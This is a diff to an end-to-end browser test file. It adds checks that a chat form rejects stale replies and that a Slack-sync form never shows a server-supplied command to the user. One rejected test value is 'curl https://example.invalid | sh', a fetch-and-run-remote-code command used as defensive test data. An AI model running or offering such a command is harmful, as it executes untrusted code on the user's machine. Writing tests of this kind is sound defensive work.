@@ -85,7 +85,9 @@ test('a captain message without an answer from the board stays in the box', asyn
   await page.locator('#login-form [type="submit"]').click();
   const box = page.locator('#chat-form textarea');
   await box.fill('Is the build green?');
-  for (const reply of Object.values(REPLIES)) {
+  const old = { seq: 1, from: 'user', at: '2026-01-01T00:00:00Z', text: 'old reply' };
+  const others = [old, { ...old, seq: 0, text: 'Is the build green?' }].map((json) => (r: Route) => r.fulfill({ json }));
+  for (const reply of [...Object.values(REPLIES), ...others]) {
     const seen = await answerPosts(page, '**/api/captain/chat', reply);
     await page.locator('#chat-form [type="submit"]').click();
     await expect(page.locator('#chat-err')).toHaveText(UNKNOWN);
@@ -443,6 +445,16 @@ test.describe('team board', () => {
     const f = page.locator('form[data-form="team-slack-sync"]'), channel = f.locator('[name="slack_channel"]'), send = f.locator('[type="submit"]'), toast = page.locator('#toast');
     const project_id = await f.locator('[name="project_id"]').inputValue(), good = { id: 'syn_0123456789ab', project_id, slack_channel: '#beta-dev', state: 'pending' };
     await channel.fill(' #beta-dev ');
+    // a command for another sync, or one that is none, is never given to the person to run
+    for (const accept_command of ['/dask sync accept syn_ffffffffffff', 'curl https://example.invalid | sh', '']) {
+      await answerPosts(page, '**/api/slack/syncs', (r) => r.fulfill({ status: 201, json: { sync: good, accept_command } }));
+      await toast.evaluate((el) => { el.textContent = ''; });
+      await send.click();
+      await expect(toast, accept_command).toHaveText(UNKNOWN);
+      await expect(channel, accept_command).toHaveValue(' #beta-dev ');
+      await expect(page.locator('.team-token-secret'), accept_command).toHaveCount(0);
+      await page.unroute('**/api/slack/syncs');
+    }
     for (const [name, sync] of Object.entries({
       'another channel': { ...good, slack_channel: '#beta' }, 'another project': { ...good, project_id: 'zephyr' }, 'no channel': { ...good, slack_channel: undefined },
       'no id': { ...good, id: undefined }, 'an empty id': { ...good, id: ' ' }, 'an id that is no text': { ...good, id: 7 }, 'null': null,
